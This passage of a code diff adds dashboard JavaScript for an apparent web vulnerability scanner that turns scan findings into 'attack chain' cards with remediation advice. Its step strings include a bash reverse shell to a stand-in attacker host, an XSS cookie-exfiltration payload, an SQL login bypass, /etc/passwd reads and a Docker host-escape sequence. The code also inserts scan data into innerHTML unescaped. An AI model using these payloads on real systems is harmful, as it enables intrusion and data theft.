+            container.style.display = 'block';
+            if (nextDiv) nextDiv.style.display = 'flex';
+            btn.textContent = 'ON';
+            btn.style.background = 'rgba(16,185,129,0.1)';
+            btn.style.borderColor = 'var(--neon-green)';
+            btn.style.color = 'var(--neon-green)';
+        } else {
+            container.style.display = 'none';
+            if (nextDiv) nextDiv.style.display = 'none';
+            btn.textContent = 'OFF';
+            btn.style.background = 'rgba(239,68,68,0.1)';
+            btn.style.borderColor = 'var(--neon-danger)';
+            btn.style.color = 'var(--neon-danger)';
+        }
+    };
+</script>
+
+{% if result %}
+<script>
+    document.addEventListener('DOMContentLoaded', function () {
+        var score = parseInt("{{ result.security_score | default(0) }}", 10) || 0;
+        var vulns = {{ (result.vulnerability_results or[]) | tojson | safe }};
+    // Use the shared updateRiskChart function (defined above)
+    updateRiskChart(score, vulns);
+    });
+</script>
+{% endif %}
+
+<!-- ══ PHASE 2: ATTACK CHAINS + MONITOR JS — always loaded ══ -->
+<script>
+    // Safe defaults — overwritten by Jinja when a result exists, or by updateUIDynamically at runtime
+    var P2_SCAN_ID = {{ (result.scan_id if result and result.scan_id else 0) | safe }};
+    var P2_SCAN_URL = {{ (result.url | tojson if result and result.url else '""') | safe }};
+
+    var SEV_COLORS = { CRITICAL: '#ff2d55', HIGH: '#ff6b35', MEDIUM: '#ffd60a', LOW: '#30d158', INFO: '#0a84ff' };
+    var SEV_BG = { CRITICAL: 'rgba(255,45,85,0.1)', HIGH: 'rgba(255,107,53,0.1)', MEDIUM: 'rgba(255,214,10,0.07)', LOW: 'rgba(48,209,88,0.06)', INFO: 'rgba(10,132,255,0.07)' };
+
+    // ── Load Attack Chains ─────────────────────────────────────────────
+    async function loadAttackChains(preLoadedResult = null) {
+        const loadingEl = document.getElementById('chainLoadingState');
+        const resultsEl = document.getElementById('chainResults');
+        const panelEl = document.getElementById('attackChainPanel');
+        const grid = document.getElementById('chainsGrid');
+
+        console.log("[ATTACK_CHAIN] loadAttackChains triggered. ID:", P2_SCAN_ID);
+
+        if (panelEl) panelEl.style.display = 'block';
+        if (loadingEl) {
+            loadingEl.style.display = 'flex';
+            loadingEl.innerHTML = '<i class="fa-solid fa-spinner fa-spin" style="color:var(--neon-blue);"></i> &nbsp;Finalizing chain analysis...';
+        }
+        if (resultsEl) resultsEl.style.display = 'none';
+
+        const apiTimeout = 12000;
+        let data = null;
+
+        try {
+            // 1. Try API if we have a valid ID
+            if (P2_SCAN_ID && P2_SCAN_ID !== 0) {
+                try {
+                    const controller = new AbortController();
+                    const timeoutId = setTimeout(() => controller.abort(), apiTimeout);
+
+                    const response = await fetch(`/api/attack_chains/${P2_SCAN_ID}`, { signal: controller.signal });
+                    clearTimeout(timeoutId);
+
+                    if (response.ok) {
+                        data = await response.json();
+                        console.log("[ATTACK_CHAIN] API data received.");
+                    }
+                } catch (apiErr) {
+                    console.warn("[ATTACK_CHAIN] API failed or timed out:", apiErr.message);
+                }
+            }
+
+            // 2. Fallback to Local Engine if no data or no ID
+            if (!data || !data.chains || data.chains.length === 0) {
+                console.log("[ATTACK_CHAIN] Falling back to local engine...");
+                const scanData = preLoadedResult || window._lastScanResult;
+                if (scanData) {
+                    const ctx = _localBuildCtx(scanData);
+                    const localChains = _localEvaluate(ctx);
+                    data = {
+                        chains: localChains,
+                        total: localChains.length,
+                        summary: `${localChains.length} chain(s) detected (local engine).`
+                    };
+                }
+            }
+
+            // 3. Guaranteed UI Cleanup
+            if (loadingEl) loadingEl.style.display = 'none';
+
+            if (data && data.chains && data.chains.length > 0) {
+                if (resultsEl) resultsEl.style.display = 'block';
+                const badge = document.getElementById('chainSummaryBadge');
+                if (badge) badge.textContent = data.summary || `${data.chains.length} attack chains identified.`;
+
+                if (grid) {
+                    grid.innerHTML = data.chains.map((c, idx) => {
+                        const col = SEV_COLORS[c.severity] || '#636366';
+                        const bg = SEV_BG[c.severity] || 'rgba(0,0,0,0.3)';
+                        const evidenceHtml = (c.evidence && c.evidence.length)
+                            ? `<div style="margin-top:12px; padding:10px; background:rgba(0,0,0,0.4); border-radius:6px; border:1px solid rgba(255,255,255,0.08);">
+                                <div style="font-size:0.65rem; color:#64748b; text-transform:uppercase; letter-spacing:1px; margin-bottom:6px; font-family:var(--font-mono);"><i class="fa-solid fa-microscope"></i> Evidence</div>
+                                ${c.evidence.map(e => `<div style="font-size:0.75rem; color:#cbd5e1; font-family:var(--font-mono); padding:2px 0; word-break:break-all;"><span style="color:${col}; opacity:0.8;">›</span> ${e}</div>`).join('')}
+                               </div>`
+                            : '';
+                        const stepsHtml = (c.steps && c.steps.length)
+                            ? `<div style="margin-top:12px; padding:10px; background:rgba(0,0,0,0.35); border-radius:6px; border:1px solid rgba(255,255,255,0.06);">
+                                <div style="font-size:0.65rem; color:#64748b; text-transform:uppercase; letter-spacing:1px; margin-bottom:8px; font-family:var(--font-mono);"><i class="fa-solid fa-stairs"></i> Attack Steps</div>
+                                ${c.steps.map((s, si) => `<div style="font-size:0.78rem; color:#94a3b8; font-family:var(--font-mono); padding:3px 0; display:flex; gap:8px;"><span style="color:${col};min-width:18px;font-weight:700;">${si + 1}.</span><span>${s}</span></div>`).join('')}
+                               </div>`
+                            : '';
+                        return `
+                        <div style="background: linear-gradient(145deg, ${bg}, rgba(10,15,40,0.8)); border:1px solid ${col}44; border-left:4px solid ${col}; border-radius:8px; overflow:hidden; box-shadow: 0 4px 15px rgba(0,0,0,0.3); transition: all 0.25s ease; animation: fadeInUp 0.4s ease forwards; animation-delay: ${Math.min(idx * 0.07, 0.5)}s;">
+                            <div style="padding:14px 16px; display:flex; justify-content:space-between; align-items:flex-start; gap:10px; border-bottom: 1px solid rgba(255,255,255,0.05);">
+                                <div>
+                                    <span style="background:${col}22; color:${col}; padding:3px 10px; border-radius:4px; border: 1px solid ${col}55; font-size:0.7rem; font-weight:800; letter-spacing:1px; font-family:var(--font-mono);"><i class="fa-solid fa-bolt" style="margin-right:4px;"></i>${c.severity}</span>
+                                    <div style="font-weight:700; color:#f8fafc; margin-top:10px; font-size:0.95rem; letter-spacing:0.3px;">${c.name}</div>
+                                </div>
+                                <div style="font-family:var(--font-mono); font-size:0.7rem; color:${col}; opacity:0.8; white-space:nowrap; background:rgba(0,0,0,0.5); padding:4px 8px; border-radius:4px; border:1px dashed ${col}44;">${c.chain_id || 'LOCAL'}</div>
+                            </div>
+                            <div style="padding:14px 16px;">
+                                <div style="font-size:0.85rem; color:#cbd5e1; line-height:1.6; margin-bottom:10px;">${c.description}</div>
+                                ${c.mitre ? `<div style="font-size:0.7rem; color:#94a3b8; font-family:var(--font-mono); margin-bottom:8px; display:inline-block; background:rgba(255,255,255,0.05); padding:4px 8px; border-radius:4px;"><i class="fa-solid fa-book-journal-whills"></i> ${c.mitre}</div>` : ''}
+                                ${evidenceHtml}
+                                ${stepsHtml}
+                                ${c.remediation ? `<div style="font-size:0.8rem; color:#4ade80; margin-top:12px; background:rgba(22,101,52,0.2); padding:10px; border-radius:6px; border:1px solid rgba(74,222,128,0.3);"><i class="fa-solid fa-shield-halved"></i> <strong>Remediation:</strong> ${c.remediation}</div>` : ''}
+                            </div>
+                        </div>`;
+                    }).join('');
+                }
+            } else {
+                if (resultsEl) {
+                    resultsEl.style.display = 'block';
+                    resultsEl.innerHTML = '<div style="padding:40px; text-align:center; color:#64748b; font-family:var(--font-mono); font-size:0.85rem;">No significant attack chains detected for this target.</div>';
+                }
+            }
+
+        } catch (err) {
+            console.error("[ATTACK_CHAIN] Fatal UI Error:", err);
+            if (loadingEl) {
+                loadingEl.style.display = 'flex';
+                loadingEl.innerHTML = `<span style="color:#ff2d55; font-family:var(--font-mono); font-size:0.82rem;"><i class="fa-solid fa-triangle-exclamation"></i> Analysis stalled: ${err.message} <button onclick="loadAttackChains()" style="background:rgba(255,45,85,0.12); border:1px solid #ff2d55; color:#ff2d55; padding:2px 10px; border-radius:4px; cursor:pointer; margin-left:8px; font-size:0.75rem;">Retry</button></span>`;
+            }
+        }
+    }
+
+    // ══════════════════════════════════════════════════════════════════════
+    // LOCAL ATTACK CHAIN ENGINE — Pure JS, Zero API, 100+ combinatorial rules
+    // No AI tokens needed. Works offline. Best-chain picker included.
+    // ══════════════════════════════════════════════════════════════════════
+
+    function _localBuildCtx(scanData) {
+        const v = scanData || {};
+        const rawVulns = v.vulnerability_results;
+        const vulns = Array.isArray(rawVulns) ? rawVulns.map(x =>
+            typeof x === 'string' ? { vulnerability_type: x, severity: 'MEDIUM', parameter: '?', payload: '' } : x
+        ) : [];
+
+        function hasVuln(...kws) {
+            return vulns.some(vv => kws.some(k => (vv.vulnerability_type || '').toLowerCase().includes(k)));
+        }
+        const tech = (v.technology || '').toLowerCase();
+        const server = (v.server || '').toLowerCase();
+        const tls = (v.tls || '').toLowerCase();
+        const cms = (v.cms_info || '').toLowerCase();
+        const wafRaw = (v.waf || '').toLowerCase();
+        const noWaf = ['none detected', 'no waf', 'not detected', 'none', 'unknown', ''].includes(wafRaw) || !wafRaw;
+        const ports = Array.isArray(v.ports) ? v.ports.map(String) : [];
+        const fuzzed = Array.isArray(v.fuzzed_files) ? v.fuzzed_files.map(String) : [];
+        const subdomains = v.subdomains || [];
+        const headers = v.present_security_headers || [];
+        const cookies = (v.cookies_secure || '').toLowerCase();
+        const robots = (v.robots_txt || '').toLowerCase();
+        const emails = v.emails || [];
+        const jsFiles = v.js_files || [];
+        const comments = v.html_comments || [];
+        const cveData = v.cve_data || {};
+        const authCreds = v.auth_creds || [];
+        const https = v.https || '';
+        const redirects = v.redirects || [];
+        const score = parseInt(v.security_score) || 50;
+
+        let cveCount = 0;
+        if (cveData && typeof cveData === 'object') {
+            if (Array.isArray(cveData)) {
+                cveCount = cveData.length;
+            } else {
+                cveCount = Object.values(cveData).reduce((a, b) => a + (Array.isArray(b) ? b.length : 1), 0);
+            }
+        }
+
+        function portOpen(...pp) { return pp.some(p => ports.some(x => x.startsWith(String(p)))); }
+
+        const adminPaths = fuzzed.filter(f => /admin|panel|dashboard|console|manager|phpmyadmin|cpanel|wp-admin|administrator/i.test(f));
+        const sensitivePaths = fuzzed.filter(f => /\.env|config|backup|\.git|secret|phpinfo|db\.sql|web\.config|settings\.py|credentials|private|id_rsa/i.test(f));
+        const apiPaths = fuzzed.filter(f => /\/api\/|\/v1\/|\/v2\/|\/graphql|\/swagger|\/openapi|\/rest\//i.test(f));
+        const exposedDbPorts = ports.filter(p => [3306, 5432, 1433, 27017, 6379, 9200, 1521, 5984, 9042, 7474].some(d => p.startsWith(String(d))));
+        const exposedSvcPorts = ports.filter(p => [21, 23, 111, 2049, 6000, 5900, 5901, 8080, 8443, 8888, 9090].some(d => p.startsWith(String(d))));
+
+        return {
+            url: v.url || '', score, risk: (v.risk || 'LOW').toUpperCase(),
+            vulns, vulnCount: vulns.length,
+            wafRaw, noWaf, wafBypassed: noWaf,
+            sqli: hasVuln('sql', 'sqli'), sqliN: vulns.filter(x => /sql|sqli/i.test(x.vulnerability_type || '')).length,
+            sqliDetails: vulns.filter(x => /sql|sqli/i.test(x.vulnerability_type || '')).slice(0, 5),
+            xss: hasVuln('xss', 'cross-site scripting', 'cross site scripting'), xssN: vulns.filter(x => /xss|cross.site/i.test(x.vulnerability_type || '')).length,
+            xssDetails: vulns.filter(x => /xss|cross.site/i.test(x.vulnerability_type || '')).slice(0, 5),
+            lfi: hasVuln('lfi', 'local file', 'path traversal', 'directory traversal'),
+            rce: hasVuln('rce', 'remote code', 'command injection', 'code execution'),
+            ssrf: hasVuln('ssrf', 'server-side request'),
+            xxe: hasVuln('xxe', 'xml external', 'xml injection'),
+            idor: hasVuln('idor', 'insecure direct object'),
+            cmdi: hasVuln('command injection', 'cmdi', 'os command'),
+            upload: hasVuln('upload', 'file upload', 'unrestricted upload'),
+            openRedirect: hasVuln('open redirect', 'redirect'),
+            csrf: hasVuln('csrf', 'cross-site request forgery'),
+            ssti: hasVuln('ssti', 'server-side template', 'template injection'),
+            deserialization: hasVuln('deserialization', 'insecure deserialization', 'object injection'),
+            jwt: hasVuln('jwt', 'json web token', 'broken authentication'),
+            graphql: hasVuln('graphql', 'introspection'),
+            cors: hasVuln('cors', 'cross-origin', 'access-control'),
+            clickjacking: hasVuln('clickjacking', 'x-frame'),
+            nosqli: hasVuln('nosql', 'nosqli', 'mongodb injection'),
+            protoPollu: hasVuln('prototype pollution'),
+            webCache: hasVuln('web cache', 'cache poisoning'),
+            hostHeader: hasVuln('host header'),
+            requestSmuggling: hasVuln('request smuggling', 'http smuggling'),
+            oauth: hasVuln('oauth', 'authorization code'),
+            subdTakeover: hasVuln('subdomain takeover', 'dangling dns'),
+            adminPaths, sensitivePaths, apiPaths, exposedDbPorts, exposedSvcPorts,
+            subdomains, headers, cookies, robots, emails, jsFiles, comments, authCreds,
+            redirects, tech, server, tls, cms, cveCount, https,
+            noHttps: !['enabled', 'yes'].includes(https.toLowerCase()),
+            weakTls: ['tlsv1', 'tlsv1.1', 'sslv3', 'sslv2', ''].includes(tls),
+            oldCms: /wordpress|joomla|drupal|magento|prestashop|typo3|opencart/.test(cms),
+            defaultCreds: authCreds.length > 0,
+            missingHeaders: Math.max(0, 7 - headers.length),
+            hasEmails: emails.length > 0,
+            hasApi: apiPaths.length > 0,
+            infoInComments: comments.length > 3,
+            hasJs: jsFiles.length > 0,
+            robotsExposes: /admin|backup|private|secret|internal|api|staging/.test(robots),
+            isPhp: /php/.test(tech + server),
+            isJava: /java|tomcat|spring|struts|jboss|weblogic/.test(tech),
+            isNode: /node|express|next|nuxt/.test(tech),
+            isPython: /python|django|flask|fastapi/.test(tech),
+            isIIS: /iis/.test(server), isNginx: /nginx/.test(server), isApache: /apache/.test(server),
+            sshOpen: portOpen(22), ftpOpen: portOpen(21), rdpOpen: portOpen(3389),
+            telnetOpen: portOpen(23), smbOpen: portOpen(445, 139), smtpOpen: portOpen(25, 587),
+            dnsOpen: portOpen(53), memcachedOpen: portOpen(11211), redisOpen: portOpen(6379),
+            elasticOpen: portOpen(9200), mongoOpen: portOpen(27017), k8sOpen: portOpen(6443, 8080),
+            dockerOpen: portOpen(2375, 2376),
+        };
+    }
+
+    function _localEvaluate(ctx) {
+        const SEV_ORDER = { CRITICAL: 5, HIGH: 4, MEDIUM: 3, LOW: 2, INFO: 1 };
+        const chains = [];
+        const seen = new Set();
+
+        function evSqli() {
+            return ctx.sqliDetails.slice(0, 3).map(d =>
+                `SQLi param=${d.parameter || '?'} type=${d.payload_type || '?'} payload=${String(d.payload || '').slice(0, 40)}`
+            );
+        }
+        function evXss() {
+            return ctx.xssDetails.slice(0, 3).map(d =>
+                `XSS param=${d.parameter || '?'} ctx=${d.context || '?'}`
+            );
+        }
+
+        function add(id, name, sev, desc, mitre, rem, ev, si, steps, combo) {
+            if (seen.has(id)) return;
+            seen.add(id);
+            // combo_score: higher = more conditions met = more realistic/dangerous chain
+            const condCount = combo || 1;
+            chains.push({
+                chain_id: id, name, severity: sev, description: desc, mitre, remediation: rem,
+                evidence: ev || [], score_impact: si || 0, steps: steps || [],
+                combo_score: condCount, sev_order: SEV_ORDER[sev] || 0
+            });
+        }
+
+        // ═══════════════ TIER 0: ULTIMATE KILL CHAINS (5+ conditions) ═══════════════
+
+        // OMEGA-001: All 5 critical conditions
+        if (ctx.noWaf && ctx.sqli && ctx.adminPaths.length && ctx.defaultCreds && ctx.rce) {
+            add('OMEGA-001', '☠ OMEGA KILL CHAIN: No WAF + SQLi + Admin + Weak Creds + RCE', 'CRITICAL',
+                'Every critical exploitation condition is simultaneously met. No WAF, confirmed SQLi, admin panel exposed, weak credentials, AND remote code execution. Full infrastructure compromise achievable in minutes with zero friction.',
+                'MITRE ATT&CK Full Kill Chain: T1190→T1078→T1548→T1059→T1505',
+                'EMERGENCY SHUTDOWN. Engage incident response team immediately. This target is trivially exploitable right now.',
+                [...evSqli().slice(0, 2), `Admin: ${ctx.adminPaths[0]}`, 'WAF: None', 'RCE confirmed', 'Weak creds'],
+                -70, ['1. No WAF → payloads reach server unfiltered', '2. SQLi: \' OR 1=1-- bypasses auth', '3. Admin panel accessible directly', '4. RCE: webshell uploaded, persistent access', '5. Weak creds: fallback direct login', '6. Full DB + OS compromise achieved'], 6);
+        }
+
+        // OMEGA-002: SQLi + RCE + No WAF + Sensitive files
+        if (ctx.sqli && ctx.rce && ctx.noWaf && ctx.sensitivePaths.length) {
+            add('OMEGA-002', '☠ SQL+RCE+No WAF+Secrets: Total Infrastructure Breach', 'CRITICAL',
+                'SQL injection, RCE, no WAF protection, and sensitive files all simultaneously present. Attacker has unrestricted database access, OS-level shell, and credentials from exposed config files. Complete infrastructure compromise.',
+                'MITRE ATT&CK T1190+T1059+T1552',
+                'Take offline immediately. Rotate all secrets. Full incident response required.',
+                [...evSqli().slice(0, 1), 'RCE confirmed', `Secrets: ${ctx.sensitivePaths[0]}`, 'WAF: None'],
+                -68, ['1. .env/config file leaks DB+API credentials', '2. SQLi dumps entire database via unfiltered HTTP', '3. RCE: upload webshell, establish reverse shell', '4. All data, secrets, and server control obtained'], 5);
+        }
+
+        // OMEGA-003: XSS + SQLi + CSRF + No HTTPS + No WAF
+        if (ctx.xss && ctx.sqli && ctx.csrf && ctx.noHttps && ctx.noWaf) {
+            add('OMEGA-003', '☠ XSS+SQLi+CSRF+HTTP+No WAF: Full Application Compromise', 'CRITICAL',
+                'Five conditions combine for a complete application-layer compromise. No encryption allows MitM injection, XSS steals sessions, SQLi extracts data, CSRF forces actions, and no WAF blocks any attack.',
+                'MITRE ATT&CK T1190+T1539+T1185+T1557',
+                'Implement HTTPS+HSTS, patch all injections, add WAF and CSRF tokens simultaneously.',
+                [...evXss().slice(0, 1), ...evSqli().slice(0, 1), 'No HTTPS', 'No WAF', 'CSRF present'],
+                -65, ['1. MitM intercepts HTTP traffic, injects payloads in-flight', '2. XSS steals admin session cookie', '3. CSRF forces privileged actions', '4. SQLi extracts all user data and credentials'], 5);
+        }
+
+        // ═══════════════ TIER 1: CRITICAL — HIGH-COMBO CHAINS ═══════════════
+
+        // KC-001: Classic kill chain
+        if (ctx.noWaf && ctx.sqli && ctx.adminPaths.length && ctx.defaultCreds) {
+            add('KC-001', '☠ KILL CHAIN: No WAF + SQLi + Admin Panel + Weak Creds', 'CRITICAL',
+                'All critical exploitation preconditions met. No WAF blocks requests, SQL injection bypasses authentication, admin panel is exposed, weak credentials confirmed. Full application compromise trivially achievable.',
+                'MITRE ATT&CK T1190→T1078→T1548→T1059',
+                'EMERGENCY: Application offline. Incident response. Patch SQLi, rotate creds, add WAF, VPN-restrict admin.',
+                [...evSqli().slice(0, 2), `Admin: ${ctx.adminPaths[0]}`, 'WAF: None', 'Weak creds'],
+                -60, ['1. Admin panel found via fuzzing', '2. SQLi: OR 1=1-- bypasses login', '3. No WAF: clean unfiltered path', '4. Weak creds: fallback login', '5. Full admin → DB dump, RCE, persistence'], 4);
+        }
+
+        // RCE-001
+        if (ctx.rce) {
+            add('RCE-001', 'Remote Code Execution (RCE) Confirmed', 'CRITICAL',
+                'RCE confirmed. Attacker runs arbitrary OS commands — backdoors, lateral movement, full data exfiltration, persistent server control.',
+                'MITRE ATT&CK T1059, T1505.003',
+                'Identify and patch the RCE vector immediately. Take offline. Audit for webshells.',
+                ['RCE confirmed via vulnerability scan'], -55,
+                ['1. RCE payload executed', '2. Webshell uploaded for persistence', '3. Pivot to internal network', '4. DB + credential exfiltration'], 2);
+        }
+
+        // CMDI-001
+        if (ctx.cmdi) {
+            add('CMDI-001', 'OS Command Injection → Direct Shell Access', 'CRITICAL',
+                'Command injection confirmed. Attacker executes arbitrary OS commands as web server process.',
+                'MITRE ATT&CK T1059, T1190',
+                'Never pass user input to OS commands. Use subprocess with argument lists. Least-privilege for web server.',
+                ['Command injection confirmed'], -50,
+                ['1. Inject: ; id | whoami `cat /etc/passwd`', '2. Confirm execution in response', '3. Reverse shell: bash -i >& /dev/tcp/attacker/4444 0>&1', '4. Pivot, credential theft, persistence'], 2);
+        }
+
+        // SSTI-001
+        if (ctx.ssti) {
+            add('SSTI-001', 'Server-Side Template Injection → RCE Path', 'CRITICAL',
+                'SSTI confirmed. In most frameworks (Jinja2, Twig, FreeMarker), SSTI leads to RCE via sandbox escapes.',
+                'MITRE ATT&CK T1190, T1059.006',
+                'Sanitise all template inputs. Use sandboxed engines. Never render user-controlled strings as templates.',
+                ['SSTI confirmed'], -50,
+                ['1. {{7*7}} or ${7*7} returns 49 → SSTI confirmed', '2. Jinja2 sandbox escape', '3. __import__("os").system() → RCE', '4. Full code execution achieved'], 2);
+        }
+
+        // DESER-001
+        if (ctx.deserialization) {
+            add('DESER-001', 'Insecure Deserialization → RCE', 'CRITICAL',
+                'Insecure deserialization detected. Crafted objects achieve RCE, privilege escalation, or DoS.',
+                'MITRE ATT&CK T1190, T1059',
+                'Never deserialize untrusted input. Use allowlists. Implement HMAC on serialized data.',
+                ['Insecure deserialization detected'], -50,
+                ['1. Craft payload with ysoserial / PHPGGC', '2. Send to deserialization endpoint', '3. Server deserializes → RCE as app user'], 2);
+        }
+
+        // SQL-001
+        if (ctx.sqli) {
+            add('SQL-001', `SQL Injection Confirmed (${ctx.sqliN} endpoint${ctx.sqliN !== 1 ? 's' : ''})`, 'CRITICAL',
+                'SQL injection confirmed. Attacker dumps entire database, bypasses authentication, modifies data, potentially achieves RCE via INTO OUTFILE or xp_cmdshell.',
+                'MITRE ATT&CK T1190',
+                'Use parameterised queries/prepared statements exclusively. Apply DB least-privilege. Deploy WAF.',
+                evSqli(), -35,
+                ['1. Error-based/blind SQLi payload triggers DB error or delay', '2. UNION SELECT extracts schema', '3. Credentials and PII extracted', '4. Escalate to OS via xp_cmdshell or INTO OUTFILE'], 1);
+        }
+
+        // KC-002: SQLi + RCE combo
+        if (ctx.sqli && ctx.rce) {
+            add('KC-002', 'SQLi + RCE: DB Dump + Shell Access Simultaneously', 'CRITICAL',
+                'Both SQLi and RCE confirmed. Attacker dumps entire DB AND executes OS commands. Complete host + data compromise.',
+                'MITRE ATT&CK T1190 + T1059',
+                'Emergency patch. Immediately audit for indicators of compromise.',
+                [...evSqli().slice(0, 2), 'RCE confirmed'], -55,
+                ['1. SQLi extracts DB credentials and user data', '2. RCE plants webshell via file write', '3. Full host + data compromise combined'], 3);
+        }
+
+        // DBX-001: No WAF + SQLi
+        if (ctx.sqli && ctx.noWaf) {
+            add('DBX-001', 'Unobstructed DB Extraction: No WAF + SQLi', 'CRITICAL',
+                'SQLi active with NO WAF. Payloads reach the DB engine unfiltered. Entire DB extractable at high speed.',
+                'MITRE ATT&CK T1190 + T1048',
+                'Deploy WAF immediately. Parameterise ALL queries. Enable DB audit logging.',
+                [...evSqli(), 'WAF: None'], -25,
+                ['1. No WAF blocks automation (sqlmap, scripts)', '2. Full UNION/error/blind extraction with zero friction', '3. Entire DB exfiltrated without rate-limit'], 3);
+        }
+
+        // DBX-002: SQLi + exposed DB port
+        if (ctx.sqli && ctx.exposedDbPorts.length) {
+            add('DBX-002', `Dual DB Access: SQLi + Exposed DB Port (${ctx.exposedDbPorts.slice(0, 3).join(', ')})`, 'CRITICAL',
+                `SQLi confirmed AND DB port(s) ${ctx.exposedDbPorts.join(', ')} internet-exposed. Two independent DB paths: HTTP-layer SQLi + direct DB connection if credentials obtained.`,
+                'MITRE ATT&CK T1190 + T1078',
+                'Close DB ports at firewall. VPN-only DB access. Patch SQLi immediately.',
+                [...evSqli(), ...ctx.exposedDbPorts.map(p => `Exposed DB port: ${p}`)], -30,
+                ['1. SQLi leaks DB credentials via error/UNION SELECT', '2. Direct DB connection via exposed port', '3. Full DB admin access bypassing web layer'], 3);
+        }
+
+        // INFO-001: Sensitive file exposure
+        if (ctx.sensitivePaths.length) {
+            add('INFO-001', `Sensitive File Exposure (${ctx.sensitivePaths.length} file${ctx.sensitivePaths.length !== 1 ? 's' : ''})`, 'CRITICAL',
+                'Critical files (.env, .git, config, backup, keys) are HTTP-accessible. May contain DB credentials, API keys, private keys, or source code.',
+                'MITRE ATT&CK T1552.001, T1213',
+                'Remove all sensitive files from web root. Block via server config. Rotate any exposed secrets.',
+                ctx.sensitivePaths.slice(0, 4).map(f => `Exposed: ${f}`), -30,
+                ['1. HTTP GET to .env/.git/config', '2. Extract DB creds, API keys, secret keys', '3. Use credentials to access DB, cloud APIs, admin panels directly'], 1);
+        }
+
+        // ATO-001: Admin + SQLi
+        if (ctx.adminPaths.length && ctx.sqli) {
+            add('ATO-001', 'Admin Panel + SQLi = Authentication Bypass', 'CRITICAL',
+                'Admin panel accessible AND SQLi confirmed. Single payload (\' OR 1=1--) bypasses login entirely.',
+                'MITRE ATT&CK T1190 + T1078',
+                'Patch SQLi. Move admin behind VPN/IP whitelist. Enforce MFA.',
+                [...ctx.adminPaths.slice(0, 2).map(p => `Admin: ${p}`), ...evSqli().slice(0, 1)], -25,
+                ['1. Admin panel located via fuzzing/robots.txt', '2. Submit: username=\' OR 1=1-- password=anything', '3. SQLi bypasses auth check', '4. Full admin dashboard access'], 3);
+        }
+
+        // ATO-002: Admin + default creds
+        if (ctx.defaultCreds && ctx.adminPaths.length) {
+            add('ATO-002', 'Default Credentials + Admin Panel = Instant Account Takeover', 'CRITICAL',
+                'Weak/default credentials confirmed AND admin panel accessible. No exploit needed — direct login.',
+                'MITRE ATT&CK T1078.001',
+                'Force credential rotation. Implement MFA. Restrict admin to VPN.',
+                [...ctx.authCreds.slice(0, 2).map(c => `Cred: ${String(c).slice(0, 60)}`), ...ctx.adminPaths.slice(0, 1).map(p => `Admin: ${p}`)], -30,
+                ['1. Credentials found via brute force or defaults', '2. Admin panel discovered', '3. Direct login → full admin access'], 3);
+        }
+
+        // ═══════════════ NEW CRITICAL: REDIS/MONGO/ELASTIC EXPOSURE ═══════════════
+
+        if (ctx.redisOpen && ctx.noWaf) {
+            add('REDIS-001', 'Redis (6379) Exposed + No WAF: Unauthenticated DB Access', 'CRITICAL',
+                'Redis is internet-facing with no WAF. Redis by default has no authentication. Attacker reads/writes all cached data, overwrites cron jobs or authorized_keys for RCE.',
+                'MITRE ATT&CK T1190, T1059',
+                'Bind Redis to 127.0.0.1. Enable requirepass. Block port 6379 at firewall.',
+                ['Redis port 6379 open', 'No WAF detected'], -45,
+                ['1. redis-cli -h target SET payload', '2. Read all keys: KEYS * → dump session tokens, credentials', '3. Write cron job or authorized_keys for RCE'], 3);
+        }
+
+        if (ctx.mongoOpen) {
+            add('MONGO-001', 'MongoDB (27017) Exposed: Unauthenticated Database Access', 'CRITICAL',
+                'MongoDB internet-facing. Default MongoDB has no auth. Attacker reads/exfiltrates all collections.',
+                'MITRE ATT&CK T1190',
+                'Enable MongoDB auth. Bind to localhost. Block port 27017 at firewall.',
+                ['MongoDB port 27017 open'], -45,
+                ['1. mongo --host target → direct connection (no auth)', '2. show dbs → enumerate all databases', '3. db.users.find() → full data exfiltration'], 2);
+        }
+
+        if (ctx.elasticOpen) {
+            add('ELASTIC-001', 'Elasticsearch (9200) Exposed: Full-Text Index Access', 'CRITICAL',
+                'Elasticsearch internet-exposed. Default Elasticsearch has no auth. All indexed data readable.',
+                'MITRE ATT&CK T1190',
+                'Enable X-Pack security. Bind to localhost. Block port 9200 at firewall.',
+                ['Elasticsearch port 9200 open'], -40,
+                ['1. curl http://target:9200/_cat/indices → list all indices', '2. curl /_search?q=* → dump all indexed data', '3. PII, credentials, business data exfiltrated'], 2);
+        }
+
+        if (ctx.dockerOpen) {
+            add('DOCKER-001', 'Docker API (2375/2376) Exposed: Container Escape → Host RCE', 'CRITICAL',
+                'Docker daemon API is internet-facing. Attacker creates privileged container mounting host filesystem, achieving host OS control.',
+                'MITRE ATT&CK T1610, T1059',
+                'Never expose Docker API to internet. Use Unix socket. Enable TLS mutual auth if remote access required.',
+                ['Docker API port exposed'], -55,
+                ['1. docker -H target:2375 ps → list containers', '2. Run privileged container: --privileged -v /:/host', '3. chroot /host → full host OS access', '4. Add SSH key, establish persistence'], 2);
+        }
+
+        // ═══════════════ TIER 2: HIGH SEVERITY ═══════════════
+
+        if (ctx.xss) {
+            add('XSS-001', `XSS Confirmed (${ctx.xssN} point${ctx.xssN !== 1 ? 's' : ''})`, 'HIGH',
+                'Cross-Site Scripting confirmed. Attacker executes arbitrary JavaScript in victim browsers — session theft, credential harvesting, keylogging, CSRF bypass.',
+                'MITRE ATT&CK T1059.007',
+                'Encode all output per context. Deploy CSP. Set HttpOnly+Secure+SameSite cookie flags.',
+                evXss(), -25,
+                ['1. Inject: <script>location="https://attacker/steal?c="+document.cookie<\/script>', '2. Cookie exfiltrated to attacker server', '3. Session token replayed \u2192 authenticated as victim', '4. Escalate: keylogger, fake login form'], 1);
+        }
+
+        // SH-001: XSS + insecure cookies
+        if (ctx.xss && (cookies.includes('no httponly') || cookies.includes('no secure') || !cookies)) {
+            add('SH-001', 'Session Hijack: XSS + Insecure Cookie Flags', 'HIGH',
+                'XSS confirmed AND cookies lack HttpOnly/Secure. JavaScript reads session tokens directly via document.cookie.',
+                'MITRE ATT&CK T1539',
+                'Set HttpOnly+Secure+SameSite=Strict on all session cookies. Patch XSS.',
+                [...evXss(), 'Cookie flags: missing HttpOnly/Secure'], -20,
+                ['1. XSS runs in browser', '2. document.cookie readable → session token stolen', '3. Token over HTTP → interceptable', '4. Full session hijack'], 3);
+        }
+
+        // CSRF-001: XSS + CSRF
+        if (ctx.xss && ctx.csrf) {
+            add('CSRF-001', 'XSS + CSRF: Bypass Token Protection, Force Actions', 'HIGH',
+                'XSS and CSRF coexist. XSS runs same-origin, bypassing CSRF token/SameSite protections, forcing privileged state-changing actions as victim.',
+                'MITRE ATT&CK T1059.007 + T1185',
+                'CSRF tokens on all state-changing endpoints. SameSite=Strict. Fix XSS.',
